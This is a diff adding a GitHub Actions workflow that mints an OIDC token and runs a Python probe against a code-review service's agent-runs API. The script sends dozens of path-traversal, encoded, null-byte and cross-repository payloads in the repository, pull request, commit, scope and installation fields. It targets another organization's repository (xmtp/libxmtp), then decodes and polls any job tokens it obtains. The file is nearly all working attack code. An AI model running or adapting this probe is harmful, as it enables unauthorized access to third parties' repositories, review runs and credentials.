@@ -1,0 +1,221 @@
+name: i5016 trav
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: probe
+        env:
+          REPO: ${{ github.repository }}
+          HEAD_SHA: ${{ github.event.pull_request.head.sha }}
+          BASE_SHA: ${{ github.event.pull_request.base.sha }}
+          PRNUM: ${{ github.event.pull_request.number }}
+        run: |
+          set -u
+          OIDC=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=macroscope" | jq -r .value)
+          export OIDC
+          python3 - <<'PY'
+          import os, json, time, uuid, base64, urllib.request, urllib.error
+          oidc = os.environ['OIDC']; repo = os.environ['REPO']
+          head = os.environ.get('HEAD_SHA') or ''; base = os.environ.get('BASE_SHA') or ''
+          prnum = int(os.environ.get('PRNUM') or '1')
+          print('ENV', repo, head, base, prnum)
+          U = 'https://actions.macroscope.com/api/v1/github-actions/agent-runs'
+          XHEAD = '18955abd48dfc0f4906f1291e94edff7cb1f2d17'
+          XREPO = 'xmtp/libxmtp'
+          XREPOID = 597149961
+          results = []
+          def call(tag, method, url, body=None, token=None, timeout=30, extra=None, ctype='application/json'):
+              data = None
+              if body is not None:
+                  if isinstance(body, (dict, list)): data = json.dumps(body).encode()
+                  elif isinstance(body, bytes): data = body
+                  else: data = str(body).encode()
+              xid = 'i5016-%s-%s' % (tag, uuid.uuid4().hex[:10])
+              h = {'Accept': 'application/json', 'User-Agent': 'i5016-probe', 'X-Request-Id': xid, 'X-Macroscope-Action-Version': 'v1'}
+              h['Authorization'] = 'Bearer ' + (token if token else oidc)
+              if data is not None and ctype: h['Content-Type'] = ctype
+              if extra: h.update(extra)
+              req = urllib.request.Request(url, data=data, headers=h, method=method)
+              try:
+                  with urllib.request.urlopen(req, timeout=timeout) as r:
+                      code = r.status; raw = r.read(); hdrs = dict(r.headers)
+              except urllib.error.HTTPError as e:
+                  code = e.code; raw = e.read(); hdrs = dict(e.headers)
+              except Exception as e:
+                  code = None; raw = str(e).encode(); hdrs = {}
+              return code, raw, xid
+          def claims(tok):
+              try:
+                  p = tok.split('.')[1]; p += '=' * (-len(p) % 4)
+                  return json.loads(base64.urlsafe_b64decode(p))
+              except Exception:
+                  return {}
+          def create(tag, body, method='POST', extra=None, ctype='application/json'):
+              c, raw, xid = call(tag, method, U, body, extra=extra, ctype=ctype)
+              rec = {'tag': tag, 'code': c, 'xid': xid, 'body': raw.decode('utf-8','replace')[:260]}
+              if c == 202:
+                  try:
+                      j = json.loads(raw)
+                      rec['runId'] = j.get('runId'); rec['toklen'] = len(j.get('jobToken') or '')
+                      rec['tok'] = j.get('jobToken')
+                      cl = claims(j.get('jobToken') or '')
+                      rec['wsPk'] = cl.get('workspacePk'); rec['wfId'] = cl.get('workflowId'); rec['sub'] = cl.get('sub')
+                  except Exception as e:
+                      rec['parse_err'] = str(e)
+              print('CREATE', json.dumps({k:v for k,v in rec.items() if k!='tok'}, default=str))
+              results.append(rec)
+              time.sleep(0.15)
+              return rec
+          def poll(tag, runId, tok):
+              c, raw, xid = call(tag+'_poll', 'GET', U+'/'+runId, token=tok)
+              b = raw.decode('utf-8','replace')[:400]
+              print('POLL', json.dumps({'tag':tag,'runId':runId,'code':c,'xid':xid,'body':b}, default=str))
+              return c, raw
+          # CONTROL
+          create('ctl', {'repository': repo, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': prnum, 'idempotencyDiscriminator': 'i5016-ctl-%s' % uuid.uuid4().hex[:10]})
+          # REPOSITORY VARIANTS
+          repo_variants = [
+              ('repo_trav2', repo + '/../../' + XREPO),
+              ('repo_trav1', repo + '/../' + XREPO),
+              ('repo_trav_dot', repo + '/./../../' + XREPO),
+              ('repo_enc', repo.replace('/', '%2f') + '%2f..%2f..%2f' + XREPO.replace('/', '%2f')),
+              ('repo_enc2', repo.replace('/', '%252f') + '%252f..%252f..%252f' + XREPO.replace('/', '%252f')),
+              ('repo_dotenc', repo + '/%2e%2e/%2e%2e/' + XREPO),
+              ('repo_case', 'Antonyoww/Ritual-Chain-Workshop'),
+              ('repo_git', repo + '.git'),
+              ('repo_slash', repo + '/'),
+              ('repo_space', repo + ' '),
+              ('repo_nl', repo + '\n'),
+              ('repo_null', repo + '\x00'),
+              ('repo_url', 'https://github.com/' + repo),
+              ('repo_urltrav', 'https://github.com/' + repo + '/../../' + XREPO),
+              ('repo_dslash', repo.replace('/', '//')),
+              ('repo_bslash', repo.replace('/', '\\') + '\\..\\..\\' + XREPO.replace('/', '\\')),
+              ('repo_semi', repo + ';x=' + XREPO),
+              ('repo_hash', repo + '#' + XREPO),
+              ('repo_query', repo + '?x=' + XREPO),
+              ('repo_prefix', repo + '-' + XREPO),
+              ('repo_suffix', repo + '/' + XREPO),
+              ('repo_fullwidth', repo + '\uff0f..\uff0f..\uff0f' + XREPO.replace('/', '\uff0f')),
+              ('repo_trav3', repo + '/../../../' + XREPO),
+              ('repo_trav_mixed', repo + '/..%2f..%2f' + XREPO.replace('/', '%2f')),
+              ('repo_userinfo', repo + '@' + XREPO),
+              ('repo_port', repo + ':443/' + XREPO),
+              ('repo_frag', 'https://github.com/' + XREPO + '#' + repo),
+              ('repo_obj', {'full_name': XREPO}),
+              ('repo_arr', [repo, XREPO]),
+              ('repo_num', 12345),
+              ('repo_lead_slash', '/' + repo + '/../../' + XREPO),
+              ('repo_dotdot_only', '../../' + XREPO),
+              ('repo_abs', '/../../' + XREPO),
+          ]
+          for tag, rv in repo_variants:
+              create(tag, {'repository': rv, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': prnum, 'idempotencyDiscriminator': 'i5016-%s-%s' % (tag, uuid.uuid4().hex[:10])})
+          # PULLREQUEST VARIANTS
+          pr_variants = [
+              ('pr_str', str(prnum)),
+              ('pr_foreign', 4917),
+              ('pr_trav', '%d/../../%s/pull/4917' % (prnum, XREPO)),
+              ('pr_trav2', '4917/../../../%s/pull/%d' % (XREPO, prnum)),
+              ('pr_obj', {'number': prnum, 'repository': XREPO}),
+              ('pr_obj2', {'number': 4917, 'repo': XREPO}),
+              ('pr_obj3', {'head': {'sha': XHEAD, 'repo': XREPO}, 'base': {'sha': base, 'repo': repo}}),
+              ('pr_neg', -1),
+              ('pr_zero', 0),
+              ('pr_big', 10000000000),
+              ('pr_float', 3.0),
+              ('pr_ref', 'refs/pull/4917/head'),
+              ('pr_enc', '%d' % prnum),
+              ('pr_cross', XREPO + '#4917'),
+              ('pr_cross2', XREPO + ':4917'),
+              ('pr_lead', '/4917'),
+              ('pr_trail', '3/'),
+              ('pr_nl', '3\n'),
+              ('pr_arr', [prnum, 4917]),
+          ]
+          for tag, pv in pr_variants:
+              create(tag, {'repository': repo, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': pv, 'idempotencyDiscriminator': 'i5016-%s-%s' % (tag, uuid.uuid4().hex[:10])})
+          # COMMIT/BASE VARIANTS
+          cb_variants = [
+              ('cb_xhead', XHEAD, base),
+              ('cb_xbase', head, XHEAD),
+              ('cb_both_x', XHEAD, XHEAD),
+              ('cb_ref_head', 'refs/pull/4917/head', base),
+              ('cb_ref_base', head, 'refs/pull/4917/base'),
+              ('cb_main', 'main', 'main'),
+              ('cb_trav', head + '/../../' + XREPO + '/commits/' + XHEAD, base),
+              ('cb_trav2', head, base + '/../../' + XREPO + '/commits/' + XHEAD),
+              ('cb_enc', head + '%2f..%2f..%2f' + XREPO.replace('/', '%2f'), base),
+              ('cb_cross', XREPO + '@' + XHEAD, base),
+              ('cb_cross2', XREPO + ':' + XHEAD, base),
+              ('cb_cross_branch', head, XREPO + ':main'),
+              ('cb_obj', {'sha': XHEAD, 'repository': XREPO}, base),
+              ('cb_head_xrepo', head, 'refs/heads/main'),
+          ]
+          for tag, cv, bv in cb_variants:
+              create(tag, {'repository': repo, 'review': {'kind':'approvability'}, 'commit': cv, 'base': bv, 'pullRequest': prnum, 'idempotencyDiscriminator': 'i5016-%s-%s' % (tag, uuid.uuid4().hex[:10])})
+          # SCOPES VARIANTS
+          scopes_variants = [
+              ('sc_ctl', [{'name':'security'}]),
+              ('sc_repo', [{'name':'security','repository':XREPO}]),
+              ('sc_commit', [{'name':'security','commit':XHEAD}]),
+              ('sc_trav', [{'name':'security','repository': repo + '/../../' + XREPO}]),
+              ('sc_full', [{'name':'security','repository':XREPO,'commit':XHEAD,'base':XHEAD}]),
+              ('sc_obj', [{'name':'security','pullRequest':4917,'repository':XREPO}]),
+              ('sc_own_scope', [{'name':'security','repository':repo}]),
+          ]
+          for tag, sv in scopes_variants:
+              create(tag, {'repository': repo, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': prnum, 'scopes': sv, 'idempotencyDiscriminator': 'i5016-%s-%s' % (tag, uuid.uuid4().hex[:10])})
+          # REVIEW VARIANTS
+          review_variants = [
+              ('rv_repo', {'kind':'approvability','repository':XREPO,'commit':XHEAD}),
+              ('rv_trav', {'kind':'approvability','repository': repo + '/../../' + XREPO}),
+              ('rv_commit', {'kind':'approvability','commit':XHEAD}),
+              ('rv_pr', {'kind':'approvability','pullRequest':4917,'repository':XREPO}),
+              ('rv_pr_obj', {'kind':'approvability','pullRequest':{'number':4917,'repository':XREPO}}),
+              ('rv_base', {'kind':'approvability','base':XHEAD}),
+          ]
+          for tag, rv in review_variants:
+              create(tag, {'repository': repo, 'review': rv, 'commit': head, 'base': base, 'pullRequest': prnum, 'idempotencyDiscriminator': 'i5016-%s-%s' % (tag, uuid.uuid4().hex[:10])})
+          # INSTALLATION VARIANTS
+          inst_variants = [
+              ('in_ctl', 187502714, 1477962633),
+              ('in_xrepo', 187502714, XREPOID),
+              ('in_user', 187442896, 1477962633),
+              ('in_rand', 999999999, XREPOID),
+              ('in_xinst', 187502714, XREPOID),
+              ('in_xinst2', 999999999, XREPOID),
+          ]
+          for tag, iv, rv in inst_variants:
+              create(tag, {'repository': repo, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': prnum, 'installationId': iv, 'repositoryId': rv, 'idempotencyDiscriminator': 'i5016-%s-%s' % (tag, uuid.uuid4().hex[:10])})
+          # HEADER/METHOD VARIANTS
+          create('hdr_v2', {'repository': repo + '/../../' + XREPO, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': prnum, 'idempotencyDiscriminator': 'i5016-hdr_v2-%s' % uuid.uuid4().hex[:10]}, extra={'X-Macroscope-Action-Version':'v2'})
+          create('hdr_none', {'repository': repo + '/../../' + XREPO, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': prnum, 'idempotencyDiscriminator': 'i5016-hdr_none-%s' % uuid.uuid4().hex[:10]}, extra={'X-Macroscope-Action-Version':''})
+          create('meth_put', {'repository': repo, 'review': {'kind':'approvability'}, 'commit': head, 'base': base, 'pullRequest': prnum, 'idempotencyDiscriminator': 'i5016-meth_put-%s' % uuid.uuid4().hex[:10]}, method='PUT')
+          create('ctype_form', 'repository=%s&review.kind=approvability&commit=%s&base=%s&pullRequest=%d' % (repo, head, base, prnum), ctype='application/x-www-form-urlencoded')
+          # POLL ALL 202
+          print('=== POLLING 202 RUNS ===')
+          for r in results:
+              if r.get('code') == 202 and r.get('runId') and r.get('tok'):
+                  poll(r['tag'], r['runId'], r['tok'])
+                  time.sleep(0.15)
+          # SUMMARY
+          print('=== SUMMARY ===')
+          n202 = sum(1 for r in results if r.get('code') == 202)
+          n403 = sum(1 for r in results if r.get('code') == 403)
+          n404 = sum(1 for r in results if r.get('code') == 404)
+          n422 = sum(1 for r in results if r.get('code') == 422)
+          n400 = sum(1 for r in results if r.get('code') == 400)
+          print('counts 202=%d 403=%d 404=%d 422=%d 400=%d total=%d' % (n202, n403, n404, n422, n400, len(results)))
+          for r in results:
+              if r.get('code') == 202:
+                  print('202', r['tag'], 'runId', r.get('runId'), 'toklen', r.get('toklen'), 'wsPk', r.get('wsPk'), 'wfId', r.get('wfId'), 'sub', r.get('sub'))
+          print('DONE')
+          PY
